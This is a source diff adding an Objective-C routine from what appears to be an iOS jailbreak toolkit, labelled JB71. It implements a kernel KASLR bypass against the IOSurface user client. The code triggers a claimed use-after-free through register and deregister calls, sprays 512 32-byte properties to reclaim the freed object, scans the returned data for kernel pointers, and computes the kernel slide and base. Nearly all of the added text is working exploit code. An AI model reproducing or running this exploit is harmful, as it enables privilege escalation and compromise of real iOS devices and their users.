@@ -47533,3 +47533,393 @@ void iosurface_uaf_propspray(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull don
         done(results);
     });
 }
+
+#pragma mark - JB71: Stale-read KASLR bypass (Blu3P1ll 512x32B groom)
+
+void iosurface_stale_read_kaslr(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB71: === Stale-Read KASLR Bypass: 512x32B Groom (Blu3P1ll) ===");
+
+        typedef void*(*ioscrfn)(void*);
+        typedef uint32_t(*iosgidfn)(void*);
+        typedef void(*iossetvalfn)(void*, void*, void*);
+        typedef void*(*ioscopyvalfn)(void*, void*);
+        typedef void(*iosremvalfn)(void*, void*);
+        typedef void*(*ioscopyallvalfn)(void*);
+        typedef int(*iosfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
+        typedef int(*iosafn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
+        typedef void(*cfrel_fn)(void*);
+
+        void *iosfh = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (!iosfh) {
+            log(@"JB71: ERROR: cannot load IOSurface.framework");
+            results[@"verdict"] = @"NO_FRAMEWORK";
+            done(results);
+            return;
+        }
+
+        ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
+        iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
+        iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
+        ioscopyvalfn sym_copyval = (ioscopyvalfn)dlsym(iosfh, "IOSurfaceCopyValue");
+        iosremvalfn sym_remval = (iosremvalfn)dlsym(iosfh, "IOSurfaceRemoveValue");
+        ioscopyallvalfn sym_copyall = (ioscopyallvalfn)dlsym(iosfh, "IOSurfaceCopyAllValues");
+        cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
+
+        iosfn sym_call = (iosfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        iosafn sym_async = (iosafn)dlsym(RTLD_DEFAULT, "IOConnectCallAsyncMethod");
+
+        log([NSString stringWithFormat:@"JB71: II0 setval=%p copyval=%p copyall=%p",
+             sym_setval, sym_copyval, sym_copyall]);
+
+        // II0: Create IOSurface
+        log(@"JB71: --- II0: Create IOSurface + UserClient ---");
+        NSDictionary *sp = @{@"IOSurfaceAllocSize": @(16384)};
+        void *surfRef = sym_create ? sym_create((__bridge void *)sp) : NULL;
+        uint32_t surfID = surfRef && sym_getid ? sym_getid(surfRef) : 0;
+
+        log([NSString stringWithFormat:@"JB71: II0 surfRef=%p surfID=%u", surfRef, surfID]);
+        results[@"ii0_surfRef"] = [NSString stringWithFormat:@"%p", surfRef];
+        results[@"ii0_surfID"] = @(surfID);
+
+        if (!surfRef || surfID == 0) {
+            results[@"verdict"] = @"NO_SURFACE";
+            done(results);
+            return;
+        }
+
+        typedef void*(*matchfn)(const char*);
+        typedef unsigned int(*getfn)(unsigned int, void*);
+        typedef int(*openfn)(unsigned int, unsigned int, uint32_t, unsigned int*);
+        typedef int(*closefn)(unsigned int);
+
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        openfn sym_open = (openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        closefn sym_sc = (closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+
+        unsigned int conn = 0;
+        {
+            void *md = sym_match("IOSurfaceRoot");
+            unsigned int svc = sym_get(0, md);
+            int okr = sym_open(svc, mach_task_self(), 0, &conn);
+            log([NSString stringWithFormat:@"JB71: II0 conn=%u svc=%u okr=0x%x", conn, svc, (unsigned)okr]);
+        }
+
+        if (!conn) {
+            results[@"verdict"] = @"NO_CONNECTION";
+            if (surfRef && sym_cfr) sym_cfr(surfRef);
+            done(results);
+            return;
+        }
+
+        unsigned int wp = 0;
+        mach_port_allocate(mach_task_self(), 1, &wp);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; jb41_dropPort(wp); sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // II1: Multiple groom attempts with 512x32-byte objects (Blu3P1ll technique)
+        log(@"JB71: --- II1: 512x32B Groom Orphan Reclaim ---");
+        int best_kptrs = 0;
+        uint64_t best_leaked = 0;
+        uint64_t kaslr_slide = 0;
+        uint64_t kernel_base = 0;
+        int winning_groom = -1;
+
+        // Blu3Jay74 showed groom #0, #1, #2 — we try up to 5
+        for (int groom = 0; groom < 5; groom++) {
+            if (isr_stopped()) break;
+
+            log([NSString stringWithFormat:@"JB71: II1 groom #%d — register+deregister (create UAF slot)", groom]);
+
+            // Phase A: Register with unique marker per groom, then deregister to free
+            uint64_t marker = 0xBB71000000000000ULL | ((uint64_t)groom << 8);
+            uint64_t regIn[3] = {surfID, marker, 0};
+            int rReg = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+            int rDereg = jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+
+            log([NSString stringWithFormat:@"JB71: II1 groom#%d reg=0x%x dereg=0x%x", groom, (unsigned)rReg, (unsigned)rDereg]);
+
+            if (rReg != 0 || rDereg != 0) {
+                log([NSString stringWithFormat:@"JB71: II1 groom#%d UAF setup failed, skip", groom]);
+                continue;
+            }
+
+            // Phase B: Spray 512 x 32-byte objects via IOSurfaceSetValue
+            // 32 bytes = 24 data + 8 metadata — matches the freed registration object size
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 512; i++) {
+                    NSString *key = [NSString stringWithFormat:@"g%d_%03d", groom, i];
+                    uint8_t val[32];
+                    memset(val, 0, 32);
+                    // Marker: 0xBP<groom><index> pattern for identification
+                    val[0] = 0xBB;
+                    val[1] = 0x71;
+                    val[2] = (uint8_t)(groom & 0xFF);
+                    val[3] = (uint8_t)(i & 0xFF);
+                    val[4] = (uint8_t)((i >> 8) & 0xFF);
+                    // Fill rest with groom-specific pattern
+                    for (int j = 5; j < 32; j++) {
+                        val[j] = (uint8_t)((groom * 37 + i + j) & 0xFF);
+                    }
+                    NSData *data = [NSData dataWithBytes:val length:32];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+                log([NSString stringWithFormat:@"JB71: II1 groom#%d sprayed 512 x 32B properties", groom]);
+            }
+
+            // Phase C: Re-register via async sel17 to read stale data from reclaimed slot
+            int rStale = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+            log([NSString stringWithFormat:@"JB71: II1 groom#%d stale_read=0x%x", groom, (unsigned)rStale]);
+
+            // Phase D: Read back ALL properties — check if any contain kernel pointers
+            int groom_kptrs = 0;
+            uint64_t groom_leaked = 0;
+            if (sym_copyall && surfRef) {
+                void *allVals = sym_copyall(surfRef);
+                if (allVals) {
+                    NSDictionary *dict = (__bridge NSDictionary *)allVals;
+                    for (NSString *key in dict) {
+                        id val = dict[key];
+                        if ([val isKindOfClass:[NSData class]]) {
+                            NSData *d = (NSData *)val;
+                            const uint8_t *bytes = (const uint8_t *)[d bytes];
+                            NSUInteger len = [d length];
+                            // Scan for kernel pointers (0xfffffe00XXXXXXXX)
+                            for (NSUInteger off = 0; off + 8 <= len; off += 8) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, bytes + off, 8);
+                                // Kernel text region: 0xfffffe0000000000 - 0xfffffe0FFFFFFFFF
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    groom_kptrs++;
+                                    if (!groom_leaked) groom_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB71: !! KPTR key=%@ off=%lu val=0x%llx",
+                                         key, (unsigned long)off, qw]);
+                                }
+                                // Also check for other kernel heap pointers (0xffffffe0XXXXXXXX)
+                                if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
+                                    groom_kptrs++;
+                                    if (!groom_leaked) groom_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB71: !! HEAP_KPTR key=%@ off=%lu val=0x%llx",
+                                         key, (unsigned long)off, qw]);
+                                }
+                            }
+                        }
+                    }
+                    sym_cfr(allVals);
+                }
+            }
+
+            // Phase E: Also try CopyValue on individual spray keys for any stale content
+            if (sym_copyval && surfRef && groom_kptrs == 0) {
+                for (int i = 0; i < 512; i += 32) {
+                    NSString *key = [NSString stringWithFormat:@"g%d_%03d", groom, i];
+                    void *v = sym_copyval(surfRef, (__bridge void *)key);
+                    if (v) {
+                        if ([(__bridge id)v isKindOfClass:[NSData class]]) {
+                            NSData *d = (__bridge NSData *)v;
+                            const uint8_t *bytes = (const uint8_t *)[d bytes];
+                            NSUInteger len = [d length];
+                            // Check if content differs from what we sprayed (stale reclaim)
+                            int differs = 0;
+                            if (len >= 5) {
+                                if (bytes[0] != 0xBB || bytes[1] != 0x71) differs = 1;
+                            }
+                            if (differs) {
+                                log([NSString stringWithFormat:@"JB71: II1 groom#%d key=%@ STALE content b0=0x%02x%02x%02x%02x len=%lu",
+                                     groom, key, bytes[0], bytes[1], bytes[2], bytes[3], (unsigned long)len]);
+                                // Scan for kernel pointers in stale content
+                                for (NSUInteger off = 0; off + 8 <= len; off += 8) {
+                                    uint64_t qw = 0;
+                                    memcpy(&qw, bytes + off, 8);
+                                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                        groom_kptrs++;
+                                        if (!groom_leaked) groom_leaked = qw;
+                                        log([NSString stringWithFormat:@"JB71: !! STALE_KPTR groom#%d off=%lu val=0x%llx",
+                                             groom, (unsigned long)off, qw]);
+                                    }
+                                }
+                            }
+                        }
+                        sym_cfr(v);
+                    }
+                }
+            }
+
+            log([NSString stringWithFormat:@"JB71: II1 groom#%d kptrs=%d leaked=0x%llx",
+                 groom, groom_kptrs, groom_leaked]);
+
+            results[[NSString stringWithFormat:@"groom%d_kptrs", groom]] = @(groom_kptrs);
+            if (groom_leaked) {
+                results[[NSString stringWithFormat:@"groom%d_leaked", groom]] = [NSString stringWithFormat:@"0x%llx", groom_leaked];
+            }
+
+            if (groom_kptrs > best_kptrs) {
+                best_kptrs = groom_kptrs;
+                best_leaked = groom_leaked;
+                winning_groom = groom;
+            }
+
+            // Cleanup: deregister and remove spray properties for this groom
+            jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+            if (sym_remval && surfRef) {
+                for (int i = 0; i < 512; i++) {
+                    NSString *key = [NSString stringWithFormat:@"g%d_%03d", groom, i];
+                    sym_remval(surfRef, (__bridge void *)key);
+                }
+            }
+
+            // If we found kernel pointers, no need to try more grooms
+            if (best_kptrs > 0) {
+                log([NSString stringWithFormat:@"JB71: II1 FOUND %d kptrs at groom#%d — stopping", best_kptrs, groom]);
+                break;
+            }
+        }
+
+        results[@"best_kptrs"] = @(best_kptrs);
+        results[@"winning_groom"] = @(winning_groom);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; jb41_dropPort(wp); sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // II2: KASLR Calculation
+        log(@"JB71: --- II2: KASLR Slide Calculation ---");
+        if (best_leaked != 0) {
+            // Known kernel text base (unslid) for arm64e iOS 27
+            uint64_t unslid_base = 0xFFFFFE0007004000ULL;
+            // The leaked pointer should be kernel text: mask off low bits to find page-aligned base
+            // Kernel slide is page-aligned (0x4000 granularity minimum, typically 0x1000000 aligned)
+            uint64_t leaked_page = best_leaked & ~0x3FFFULL;
+            kaslr_slide = leaked_page - unslid_base;
+            kernel_base = unslid_base + kaslr_slide;
+
+            log([NSString stringWithFormat:@"JB71: II2 leaked=0x%llx unslid=0x%llx", best_leaked, unslid_base]);
+            log([NSString stringWithFormat:@"JB71: II2 slide=0x%llx base=0x%llx", kaslr_slide, kernel_base]);
+
+            results[@"kaslr_slide"] = [NSString stringWithFormat:@"0x%llx", kaslr_slide];
+            results[@"kernel_base"] = [NSString stringWithFormat:@"0x%llx", kernel_base];
+
+            // Validate: slide should be reasonable (< 0x100000000, page-aligned)
+            if (kaslr_slide < 0x100000000ULL && (kaslr_slide & 0x3FFF) == 0) {
+                log([NSString stringWithFormat:@"JB71: II2 VALID slide=0x%llx (%.1f MB)",
+                     kaslr_slide, (double)kaslr_slide / (1024.0 * 1024.0)]);
+                results[@"slide_valid"] = @(1);
+            } else {
+                log([NSString stringWithFormat:@"JB71: II2 SUSPICIOUS slide=0x%llx — may not be text ptr", kaslr_slide]);
+                results[@"slide_valid"] = @(0);
+            }
+        } else {
+            log(@"JB71: II2 no kernel pointer leaked — cannot calculate KASLR");
+            results[@"kaslr_slide"] = @"NONE";
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; jb41_dropPort(wp); sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // II3: V-candidates — attempt additional stale reads with varied groom patterns
+        log(@"JB71: --- II3: V-Candidates Verification ---");
+        int ii3_verified = 0;
+        if (best_leaked != 0) {
+            // Do 3 more UAF cycles to confirm the leak is consistent
+            for (int v = 0; v < 3; v++) {
+                if (isr_stopped()) break;
+
+                uint64_t regIn[3] = {surfID, 0xCC71000000000000ULL | ((uint64_t)v << 8), 0};
+                jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+                jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+
+                // Spray 512 x 32B again
+                if (sym_setval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"v%d_%03d", v, i];
+                        uint8_t val[32];
+                        memset(val, 0xCC, 32);
+                        val[0] = 0xCC;
+                        val[1] = 0x71;
+                        val[2] = (uint8_t)v;
+                        val[3] = (uint8_t)(i & 0xFF);
+                        NSData *data = [NSData dataWithBytes:val length:32];
+                        sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                    }
+                }
+
+                jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+
+                // Check for kernel pointers in this verification round
+                int v_kptrs = 0;
+                uint64_t v_leaked = 0;
+                if (sym_copyall && surfRef) {
+                    void *allVals = sym_copyall(surfRef);
+                    if (allVals) {
+                        NSDictionary *dict = (__bridge NSDictionary *)allVals;
+                        for (NSString *key in dict) {
+                            if (![key hasPrefix:[NSString stringWithFormat:@"v%d_", v]]) continue;
+                            id val = dict[key];
+                            if ([val isKindOfClass:[NSData class]]) {
+                                NSData *d = (NSData *)val;
+                                const uint8_t *bytes = (const uint8_t *)[d bytes];
+                                NSUInteger len = [d length];
+                                for (NSUInteger off = 0; off + 8 <= len; off += 8) {
+                                    uint64_t qw = 0;
+                                    memcpy(&qw, bytes + off, 8);
+                                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                        v_kptrs++;
+                                        if (!v_leaked) v_leaked = qw;
+                                    }
+                                }
+                            }
+                        }
+                        sym_cfr(allVals);
+                    }
+                }
+
+                log([NSString stringWithFormat:@"JB71: II3 v-cand#%d kptrs=%d leaked=0x%llx", v, v_kptrs, v_leaked]);
+
+                // Verify: does this leak point to same kernel region?
+                if (v_leaked != 0 && best_leaked != 0) {
+                    uint64_t diff = (v_leaked > best_leaked) ? (v_leaked - best_leaked) : (best_leaked - v_leaked);
+                    if (diff < 0x10000000ULL) {
+                        ii3_verified++;
+                        log([NSString stringWithFormat:@"JB71: II3 v-cand#%d CONSISTENT diff=0x%llx", v, diff]);
+                    }
+                }
+
+                // Cleanup verification spray
+                jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+                if (sym_remval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"v%d_%03d", v, i];
+                        sym_remval(surfRef, (__bridge void *)key);
+                    }
+                }
+            }
+        }
+
+        results[@"ii3_verified"] = @(ii3_verified);
+        log([NSString stringWithFormat:@"JB71: II3 verified=%d/3", ii3_verified]);
+
+        // Verdict
+        NSString *verdict = @"NO_LEAK";
+        if (best_kptrs > 0 && kaslr_slide != 0 && ii3_verified >= 2) {
+            verdict = [NSString stringWithFormat:@"KASLR_BYPASS_slide_0x%llx_base_0x%llx_v%d",
+                       kaslr_slide, kernel_base, ii3_verified];
+        } else if (best_kptrs > 0 && kaslr_slide != 0) {
+            verdict = [NSString stringWithFormat:@"PARTIAL_LEAK_slide_0x%llx_v%d",
+                       kaslr_slide, ii3_verified];
+        } else if (best_kptrs > 0) {
+            verdict = [NSString stringWithFormat:@"KPTR_%d_no_slide_groom%d",
+                       best_kptrs, winning_groom];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_512x32B_%u", surfID];
+        }
+
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB71: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB71-staleread-checkpoint.json", results);
+
+        jb41_dropPort(wp);
+        sym_sc(conn);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
